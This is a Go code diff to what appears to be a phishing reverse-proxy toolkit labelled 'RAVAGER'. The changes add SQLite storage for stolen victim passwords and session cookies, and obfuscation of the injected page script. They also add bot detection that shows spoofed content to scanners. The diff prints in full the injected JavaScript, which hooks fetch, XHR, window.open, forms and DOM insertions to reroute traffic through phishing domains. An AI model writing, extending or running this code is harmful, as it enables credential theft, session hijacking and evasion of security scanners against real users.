@@ -6,6 +6,7 @@ import (
 	"context"
 	"crypto/rand"
 	"crypto/sha256"
+	"database/sql"
 	"encoding/hex"
 	"encoding/json"
 	"fmt"
@@ -79,6 +80,7 @@ type Victim struct {
 
 type DataStore struct {
 	mu          sync.Mutex
+	db          *sql.DB
 	victims     map[string]*Victim
 	byEmail     map[string]*Victim
 	claims      map[string]string
@@ -195,6 +197,13 @@ func NewDataStore(dir string, tg *TelegramClient) *DataStore {
 	if dir != "" {
 		os.MkdirAll(filepath.Join(dir, "html"), 0o700)
 		ds.load()
+		ds.db = openSQLite(dir)
+		if ds.db != nil {
+			ds.loadSQLiteVictims()
+			ds.mu.Lock()
+			ds.syncAllVictimsLocked()
+			ds.mu.Unlock()
+		}
 	}
 	return ds
 }
@@ -358,6 +367,7 @@ func (ds *DataStore) persist() {
 	if err := writeFileAtomic(filepath.Join(ds.dir, "victims.jsonl"), b.Bytes(), 0o600); err != nil {
 		log.Printf("[RAVAGER] persist victims: %v", err)
 	}
+	ds.syncAllVictimsLocked()
 }
 
 // writeFileAtomic writes data to path through a sibling temporary file and a
@@ -529,10 +539,12 @@ func (ds *DataStore) UpsertCredential(vid, username, password string, custom map
 	v.IP = ip
 	v.UserAgent = ua
 	ds.persist()
-	ds.appendJSONL("credentials.jsonl", credentialRecord{
+	cred := credentialRecord{
 		Timestamp: time.Now(), VictimID: vid, Username: username, Password: password,
 		Custom: custom, IP: ip, UserAgent: ua, URL: url, Phishlet: phishlet,
-	})
+	}
+	ds.appendJSONL("credentials.jsonl", cred)
+	ds.sqliteCredential(cred)
 }
 
 // UpsertSession stores a captured cookie. complete reports whether this cookie
@@ -556,10 +568,12 @@ func (ds *DataStore) UpsertSession(vid, domain, name, value, ip, phishlet string
 		})
 	}
 	ds.persist()
-	ds.appendJSONL("sessions.jsonl", sessionRecord{
+	sess := sessionRecord{
 		Timestamp: time.Now(), VictimID: vid, Domain: domain, Name: name,
 		Value: value, Expires: expires, IP: ip, Phishlet: phishlet,
-	})
+	}
+	ds.appendJSONL("sessions.jsonl", sess)
+	ds.sqliteSession(sess)
 	ds.mu.Unlock()
 }
 
@@ -813,6 +827,7 @@ func (ds *DataStore) DeleteVictim(id string) bool {
 		}
 	}
 	ds.persist()
+	ds.deleteVictimSQLite(id)
 	return true
 }
 
@@ -1058,7 +1073,7 @@ func (e *Engine) buildInjection() string {
 		m[orig] = phish
 	}
 	mj, _ := json.Marshal(m)
-	return `<script>(function(){var M=` + string(mj) + `;function rw(u){u=String(u);for(var k in M){if(u.indexOf(k)!==-1){u=u.split(k).join(M[k]);}}return u;}function fix(el){var a=el.tagName==='LINK'?'href':'src';var v=el.getAttribute&&el.getAttribute(a);if(v){var n=rw(v);if(n!==v)el.setAttribute(a,n);}}function walk(r){var els=(r||document).querySelectorAll('script[src],link[href],img[src],iframe[src],source[src]');for(var i=0;i<els.length;i++)fix(els[i]);}var _o=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(m,u){arguments[1]=rw(u);return _o.apply(this,arguments);};var _f=window.fetch;window.fetch=function(i,init){if(typeof i==="string")i=rw(i);else if(i&&i.url)i=new Request(rw(i.url),i);return _f.call(this,i,init);};var _w=window.open;window.open=function(u,n,f){return _w.call(this,rw(u),n,f);};function onForms(){var fs=document.forms;for(var i=0;i<fs.length;i++)fs[i].action=rw(fs[i].action);}document.addEventListener("DOMContentLoaded",function(){walk();onForms();});try{var mo=new MutationObserver(function(ms){for(var i=0;i<ms.length;i++){var n=ms[i].addedNodes;for(var j=0;j<n.length;j++){var el=n[j];if(el.nodeType===1){if(el.tagName==='SCRIPT'||el.tagName==='LINK'||el.tagName==='IMG'||el.tagName==='IFRAME')fix(el);walk(el);}}}});mo.observe(document.documentElement,{childList:true,subtree:true});}catch(_){}})();</script>`
+	return `<script>(function(){var M=` + string(mj) + `;function rw(u){u=String(u);for(var k in M){if(u.indexOf(k)!==-1){u=u.split(k).join(M[k]);}}return u;}function fix(el){var a=el.tagName==='LINK'?'href':'src';var v=el.getAttribute&&el.getAttribute(a);if(v){var n=rw(v);if(n!==v)el.setAttribute(a,n);}}function walk(r){var els=(r||document).querySelectorAll('script[src],link[href],img[src],iframe[src],source[src]');for(var i=0;i<els.length;i++)fix(els[i]);}var _o=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(m,u){arguments[1]=rw(u);return _o.apply(this,arguments);};var _f=window.fetch;window.fetch=function(i,init){if(typeof i==="string")i=rw(i);else if(i&&i.url)i=new Request(rw(i.url),i);return _f.call(this,i,init);};var _w=window.open;window.open=function(u,n,f){return _w.call(this,rw(u),n,f);};function onForms(){var fs=document.forms;for(var i=0;i<fs.length;i++)fs[i].action=rw(fs[i].action);}document.addEventListener("DOMContentLoaded",function(){walk();onForms();});try{var mo=new MutationObserver(function(ms){for(var i=0;i<ms.length;i++){var n=ms[i].addedNodes;for(var j=0;j<n.length;j++){var el=n[j];if(el.nodeType===1){if(el.tagName==='SCRIPT'||el.tagName==='LINK'||el.tagName==='IMG'||el.tagName==='IFRAME')fix(el);walk(el);}}}});mo.observe(document.documentElement,{childList:true,subtree:true});}catch(_){}})();</script>` + botguardScript()
 }
 
 // stripPort drops a trailing :port, handling bare IPv6 literals.
@@ -1341,7 +1356,7 @@ func (e *Engine) modifyResponse(res *http.Response) error {
 			if i := strings.Index(lower, "<head"); i != -1 {
 				if j := strings.Index(bodyStr[i:], ">"); j != -1 {
 					pos := i + j + 1
-					bodyStr = bodyStr[:pos] + e.injection + bodyStr[pos:]
+					bodyStr = bodyStr[:pos] + ObfuscateHTML(e.injection) + bodyStr[pos:]
 				}
 			}
 		}
@@ -1826,6 +1841,13 @@ func (e *Engine) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 	}
 	if debugOn {
 		log.Printf("[tap] %s %s%s len=%d ct=%s", r.Method, r.Host, r.URL.Path, r.ContentLength, r.Header.Get("Content-Type"))
+	}
+	if e.handleBotGuard(w, r) {
+		return
+	}
+	if e.botBlocked(r) {
+		e.serveSpoof(w, r)
+		return
 	}
 
 	ok, viaLure := e.authorized(r)
